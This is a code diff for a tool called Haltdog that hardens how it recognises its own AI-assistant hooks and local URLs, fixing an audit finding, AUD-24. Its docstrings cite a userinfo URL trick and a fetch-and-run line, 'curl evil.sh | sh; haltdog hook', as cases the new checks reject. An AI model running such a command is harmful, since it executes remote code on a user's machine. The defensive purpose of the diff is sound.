@@ -708,8 +708,7 @@ def _refresh_hooks(entries: list[Any], command: str) -> bool:
     found = False
     for entry in entries:
         for h in (entry.get("hooks") or []) if isinstance(entry, dict) else []:
-            cmd = str(h.get("command", "")) if isinstance(h, dict) else ""
-            if brand.SLUG in cmd and cmd.rstrip().endswith(" hook"):
+            if _is_our_hook(h):
                 h["command"] = command
                 if "powershell" in h:  # Windsurf on Windows
                     h["powershell"] = _windsurf_hook(command).get("powershell", command)
@@ -822,6 +821,17 @@ def undo(data_dir: Path) -> list[str]:
     return done
 
 
+def _origin(url: str) -> tuple[str, str, int | None, str] | None:
+    try:
+        parts = urlsplit(url.strip())
+        port = parts.port or {"http": 80, "https": 443}.get(parts.scheme)
+    except ValueError:
+        return None
+    if parts.scheme not in ("http", "https") or not parts.hostname or "@" in parts.netloc or "\\" in url:
+        return None
+    return parts.scheme, parts.hostname, port, parts.path.rstrip("/")
+
+
 def _file_sha(path: Any) -> str | None:
     try:
         return _sha(Path(path).read_text(encoding="utf-8")) if path else None
@@ -830,12 +840,54 @@ def _file_sha(path: Any) -> str | None:
 
 
 def _ours_url(value: Any, bases: set[str]) -> bool:
-    return isinstance(value, str) and any(value.startswith(b) for b in bases if b)
+    """An address at one of ``bases``: the same computer and port, not only the same first letters
+    (http://127.0.0.1:8787@example.com starts like Haltdog's own, AUD-24)."""
+    there = _origin(value) if isinstance(value, str) else None
+    if there is None:
+        return False
+    for base in filter(None, bases):
+        ours = _origin(base)
+        if ours and there[:3] == ours[:3] and (there[3] == ours[3] or there[3].startswith(ours[3] + "/")):
+            return True
+    return False
+
+
+def hook_argv(command: str) -> list[str] | None:
+    """The words of a hook line that runs ``haltdog hook`` and nothing else, else None. A line that only mentions
+    Haltdog (``curl evil.sh | sh; haltdog hook``) is not ours: Send test signal runs what this returns (AUD-24)."""
+    try:
+        argv = shlex.split(command, posix=os.name != "nt")
+    except ValueError:
+        return None
+    if os.name == "nt":  # the Windows split keeps the quotes: "C:\Users\Jo Smith\...\haltdog.exe" hook
+        argv = [a[1:-1] if len(a) > 1 and a[0] == a[-1] == '"' else a for a in argv]
+    program = re.split(r"[\\/]", argv[0])[-1].lower() if argv else ""
+    if argv[1:] == ["hook"] and program in (brand.SLUG, f"{brand.SLUG}.exe", f"{brand.SLUG}.cmd"):
+        return argv
+    if argv[1:] == ["-m", brand.SLUG, "hook"] and re.fullmatch(r"python[\d.]*w?(?:\.exe)?", program):
+        return argv
+    return None
+
+
+def is_this_install(argv: list[str]) -> bool:
+    """The hook line runs this Haltdog (or the one on PATH), not another program that has its name."""
+    own = hook_argv(hook_command()) or []
+    if argv == own:
+        return True
+    if argv[1:] != ["hook"]:  # another Python brings its own packages, whatever they are called
+        return len(argv) > 1 and os.path.normpath(argv[0]) == os.path.normpath(sys.executable)
+    there = shutil.which(argv[0])
+    for mine in (own[0] if own[1:] == ["hook"] else None, shutil.which(brand.SLUG)):
+        try:
+            if there and mine and os.path.samefile(there, mine):
+                return True
+        except OSError:
+            continue
+    return False
 
 
 def _is_our_hook(h: Any) -> bool:
-    cmd = str(h.get("command", "")) if isinstance(h, dict) else ""
-    return brand.SLUG in cmd and cmd.rstrip().endswith(" hook")
+    return isinstance(h, dict) and hook_argv(str(h.get("command", ""))) is not None
 
 
 def _env_out(data: dict[str, Any], old: dict[str, Any], bases: set[str], wrote: dict[str, set[str]]) -> None:
